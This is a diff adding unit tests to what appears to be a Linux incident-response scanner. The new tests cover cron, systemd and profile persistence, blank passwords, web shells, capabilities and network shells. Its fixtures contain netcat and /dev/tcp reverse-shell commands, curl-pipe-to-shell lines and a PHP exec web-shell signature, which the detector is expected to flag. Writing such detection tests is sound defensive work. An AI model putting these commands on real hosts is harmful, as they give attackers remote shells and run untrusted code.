@@ -25,6 +25,7 @@ class ReaperTest(unittest.TestCase):
         self.app = Path(temp.name) / "app"
         self.root = Path(temp.name) / "root"
         self.root.mkdir()
+        self.redirected = set()
         for folder in ("modules", "tools", "iocs"):
             shutil.copytree(REPO / folder, self.app / folder)
         shutil.copy(REPO / "reaper.sh", self.app)
@@ -41,6 +42,9 @@ class ReaperTest(unittest.TestCase):
     def redirect(self, script):
         """Point a script's absolute system paths at the fixture folder."""
         path = self.app / script
+        if script in self.redirected:
+            return
+        self.redirected.add(script)
         path.write_text(SYSTEM_PATHS.sub(lambda m: f"{self.root}{m.group(0)}", path.read_text()))
 
     def bash(self, body, source=True):
@@ -168,6 +172,64 @@ class PersistenceTests(ReaperTest):
         self.fixture("/etc/systemd/system/bad.service", "[Service]\nExecStart=/dev/shm/agent\n")
         self.assertIn("Suspicious systemd service", self.run_module("persistence_detection").stdout)
 
+    def test_cron_reverse_shells_are_reported_and_normal_jobs_are_not(self):
+        for command, expected in (
+            ("/usr/bin/nc 203.0.113.5 4444 -e /bin/sh", True), ("nc 203.0.113.5 4444", True),
+            ("bash -i >& /dev/tcp/203.0.113.5/4444 0>&1", True), ("/bin/sh -i", True),
+            ("/usr/bin/rsync -a /home /backup", False), ("ssh -i /root/key backup@example.invalid", False),
+            ("/usr/bin/backup >/dev/null 2>&1", False),
+        ):
+            with self.subTest(command=command):
+                self.fixture("/etc/cron.d/job", f"* * * * * root {command}\n")
+                output = self.run_module("persistence_detection").stdout
+                self.assertEqual("Suspicious crontab entry" in output, expected)
+
+    def unit_is_reported(self, exec_line):
+        self.fixture("/etc/systemd/system/test.service", f"[Service]\n{exec_line}\n")
+        return "Suspicious systemd service" in self.run_module("persistence_detection").stdout
+
+    def test_attacker_systemd_units_are_reported(self):
+        for command in (
+            "/usr/bin/nc 203.0.113.5 4444", "/bin/sh -c 'curl http://example.invalid/x | sh'",
+            "/bin/bash -i", "/bin/bash -c 'exec 3<>/dev/tcp/203.0.113.5/4444'", "/var/tmp/agent", "/tmp/agent",
+        ):
+            with self.subTest(command=command):
+                self.assertTrue(self.unit_is_reported(f"ExecStart={command}"))
+
+    def test_standard_ubuntu_units_are_not_reported(self):
+        for command in (
+            "!!/usr/lib/systemd/systemd-timesyncd", "/usr/bin/rsync --daemon --no-detach",
+            "/usr/bin/kmod static-nodes --format=tmpfiles --output=/run/tmpfiles.d/static-nodes.conf",
+            "-/usr/lib/systemd/systemd-sulogin-shell emergency",
+        ):
+            with self.subTest(command=command):
+                self.assertFalse(self.unit_is_reported(f"ExecStart={command}"))
+
+    def test_unit_is_reported_once_when_lib_links_to_usr_lib(self):
+        self.fixture("/usr/lib/systemd/system/bad.service", "[Service]\nExecStart=/tmp/agent\n")
+        (self.root / "lib").symlink_to(self.root / "usr/lib")
+        self.assertEqual(self.run_module("persistence_detection").stdout.count("Suspicious systemd service"), 1)
+
+    def test_profile_functions_are_not_reported(self):
+        self.fixture("/etc/profile.d/ok.sh", "function sync_once { true; }\n")
+        self.assertIn("No suspicious global shell profile", self.run_module("persistence_detection").stdout)
+
+    def test_profile_download_is_reported(self):
+        self.fixture("/etc/profile.d/bad.sh", "curl -s http://example.invalid/x | bash\n")
+        self.assertIn("Potential persistence hook", self.run_module("persistence_detection").stdout)
+
+
+class SystemInfoTests(ReaperTest):
+    def blank_accounts(self, shadow):
+        self.fixture("/etc/shadow", shadow)
+        return self.run_module("system_info").stdout
+
+    def test_blank_password_is_reported(self):
+        self.assertIn("blank passwords in shadow: guest", self.blank_accounts("root:*:1::::::\nguest::1::::::\n"))
+
+    def test_locked_accounts_are_not_reported(self):
+        self.assertIn("No accounts with blank", self.blank_accounts("root:*:1::::::\nbin:!:1::::::\nme:!!:1::::::\n"))
+
 
 class MalwareTests(ReaperTest):
     STUBS = "ps() { :; }"
@@ -184,6 +246,9 @@ class MalwareTests(ReaperTest):
 
     def test_clean_page_is_not_reported(self):
         self.assertIn("No web shells", self.scan("index.php", "<?php echo 'hello'; ?>"))
+
+    def test_each_web_shell_is_reported_once(self):
+        self.assertEqual(self.scan("html/c99.php", "<?php ?>").count("filename detected"), 1)
 
     def test_exec_signature_is_reported(self):
         self.assertIn("signature matched", self.scan("index.php", "<?php exec($_GET['x']); ?>"))
@@ -208,6 +273,39 @@ def ss_stub(peer):
     return f"ss() {{ printf '%s\\n' '{SS_HEADER}' 'ESTAB 0 0 192.0.2.10:50000 {peer}'; }}"
 
 
+class CapabilityTests(ReaperTest):
+    def is_reported(self, line):
+        stubs = f"getcap() {{ echo '{line}'; }}\ngetent() {{ :; }}\nwhich() {{ return 1; }}"
+        return "can lead to root" in self.run_module("privesc_analysis", stubs).stdout
+
+    def test_only_risky_capabilities_are_reported(self):
+        for line, expected in (
+            ("/opt/tool cap_setuid=ep", True), ("/usr/bin/python3 cap_sys_admin,cap_net_raw=eip", True),
+            ("/usr/bin/ping cap_net_raw=ep", False), ("/usr/bin/newuidmap cap_setuid=ep", False),
+        ):
+            with self.subTest(line=line):
+                self.assertEqual(self.is_reported(line), expected)
+
+
+class IntegrityTests(ReaperTest):
+    def is_reported(self, tool, line):
+        hide = "dpkg" if tool == "rpm" else "rpm"
+        stubs = (
+            f'command() {{ case "$2" in {tool}) return 0;; {hide}) return 1;; esac; builtin command "$@"; }}\n'
+            f"{tool}() {{ echo '{line}'; return 1; }}"
+        )
+        return "Modified system utility" in self.run_module("rootkit_check", stubs).stdout
+
+    def test_changed_system_binaries_are_reported(self):
+        self.assertTrue(self.is_reported("dpkg", "??5??????   /usr/bin/w"))
+        self.assertTrue(self.is_reported("rpm", "S.5....T.    /usr/bin/w"))
+        self.assertTrue(self.is_reported("rpm", "missing     /usr/bin/w"))
+
+    def test_other_changes_are_not_reported(self):
+        self.assertFalse(self.is_reported("dpkg", "??5?????? c /etc/login.defs"))
+        self.assertFalse(self.is_reported("rpm", ".......T.    /usr/bin/w"))
+
+
 class NetworkTests(ReaperTest):
     def hunt(self, listed, peer):
         (self.app / "iocs/malicious_ips.txt").write_text(f"# comment\n{listed}\n")
@@ -229,6 +327,26 @@ class NetworkTests(ReaperTest):
     def test_common_attacker_port_is_reported(self):
         stubs = ss_stub("203.0.113.5:4444") + "\nip() { :; }"
         self.assertIn("offensive/attacker ports", self.run_module("network_forensics", stubs).stdout)
+
+    def shell_is_reported(self, line, netstat=False):
+        stubs = f"ip() {{ :; }}\nss() {{ echo '{line}'; }}"
+        if netstat:
+            stubs = (
+                'command() { [ "$2" = ss ] && return 1; builtin command "$@"; }\n'
+                f"ip() {{ :; }}\nnetstat() {{ echo '{line}'; }}"
+            )
+        return "shell or interpreter" in self.run_module("network_forensics", stubs).stdout
+
+    def test_only_shell_processes_are_reported(self):
+        for name, expected in (
+            ("bash", True), ("sh", True), ("nc", True), ("nc.openbsd", True), ("python3.12", True),
+            ("sshd", False), ("ssh", False), ("rsync", False), ("systemd-resolve", False),
+        ):
+            with self.subTest(name=name):
+                ss_line = f'ESTAB 0 0 192.0.2.10:22 198.51.100.7:50000 users:(("{name}",pid=7,fd=3))'
+                netstat_line = f"tcp 0 0 192.0.2.10:22 198.51.100.7:50000 ESTABLISHED 7/{name}"
+                self.assertEqual(self.shell_is_reported(ss_line), expected)
+                self.assertEqual(self.shell_is_reported(netstat_line, netstat=True), expected)
 
     def netstat_hunt(self, listed, peer):
         (self.app / "iocs/malicious_ips.txt").write_text(f"{listed}\n")
